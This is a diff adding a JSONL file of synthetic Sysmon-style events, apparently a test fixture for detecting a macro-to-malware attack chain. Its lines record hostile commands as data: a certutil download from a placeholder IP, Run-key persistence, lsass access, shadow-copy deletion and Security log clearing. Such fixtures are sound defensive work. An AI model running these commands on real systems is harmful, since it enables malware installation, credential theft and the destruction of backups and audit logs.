@@ -1,0 +1,12 @@
+{"ts":1000,"category":"process_creation","ProcessId":4000,"ParentProcessId":3900,"Image":"C:\\Windows\\explorer.exe","CommandLine":"C:\\Windows\\explorer.exe","ParentImage":"C:\\Windows\\System32\\userinit.exe"}
+{"ts":60000,"category":"process_creation","ProcessId":5000,"ParentProcessId":4000,"Image":"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE","CommandLine":"WINWORD.EXE /n C:\\Users\\a\\Downloads\\invoice.docm"}
+{"ts":65000,"category":"process_creation","ProcessId":5100,"ParentProcessId":5000,"Image":"C:\\Windows\\System32\\cmd.exe","CommandLine":"cmd /c start /b powershell"}
+{"ts":65500,"category":"process_creation","ProcessId":5200,"ParentProcessId":5100,"Image":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell -nop -w hidden -enc VwByAGkAdABlAC0ASABvAHMAdAAgAHQAZQBzAHQA"}
+{"ts":65600,"category":"process_termination","ProcessId":5100}
+{"ts":68000,"category":"process_creation","ProcessId":5300,"ParentProcessId":5200,"Image":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil -urlcache -f http://203.0.113.5/u.txt C:\\Users\\Public\\u.exe"}
+{"ts":68200,"category":"network_connection","ProcessId":5300,"DestinationIp":"203.0.113.5","DestinationPort":80}
+{"ts":70000,"category":"registry_set","ProcessId":5200,"TargetObject":"HKU\\S-1-5-21\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater","Details":"C:\\Users\\Public\\u.exe"}
+{"ts":71000,"category":"process_creation","ProcessId":5400,"ParentProcessId":5200,"Image":"C:\\Users\\Public\\u.exe","CommandLine":"C:\\Users\\Public\\u.exe"}
+{"ts":72000,"category":"process_access","SourceProcessId":5400,"SourceImage":"C:\\Users\\Public\\u.exe","TargetProcessId":700,"TargetImage":"C:\\Windows\\System32\\lsass.exe","GrantedAccess":"0x1010"}
+{"ts":80000,"category":"process_creation","ProcessId":5500,"ParentProcessId":5400,"Image":"C:\\Windows\\System32\\vssadmin.exe","CommandLine":"vssadmin delete shadows /all /quiet"}
+{"ts":81000,"category":"process_creation","ProcessId":5600,"ParentProcessId":5400,"Image":"C:\\Windows\\System32\\wevtutil.exe","CommandLine":"wevtutil cl Security"}
